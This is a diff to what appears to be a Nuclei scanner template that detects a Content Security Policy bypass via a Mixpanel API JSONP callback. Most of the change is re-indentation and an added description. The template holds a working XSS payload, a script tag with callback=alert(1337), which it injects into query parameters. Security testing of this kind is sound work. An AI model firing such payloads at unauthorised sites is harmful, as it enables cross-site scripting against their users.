@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,mixpanel-api,vuln
 
+  description: A Content Security Policy (CSP) designed to prevent web attacks can be bypassed through the Mixpanel API. This weakens protection against malicious script injection (XSS). The IT security team or web developers should review and update the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "mixpanel.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "mixpanel.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: mixpanel_api_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: mixpanel_api_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://api.mixpanel.com/track/?callback=alert(1337)"></script>'
+  payloads:
+    injection:
+    - '<script src="https://api.mixpanel.com/track/?callback=alert(1337)"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "mixpanel_api_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "mixpanel_api_csp_xss == true"
 # digest: 4a0a0047304502201b17345074a95053ee51667004c5156a0975416415ca5e454915e1ed313922bc022100d2e32865008ef61c7e964e6d77369782e0b5616e2902ae4d3fbb441f7e63806f:922c64590222798bb761d5b6d8e72950
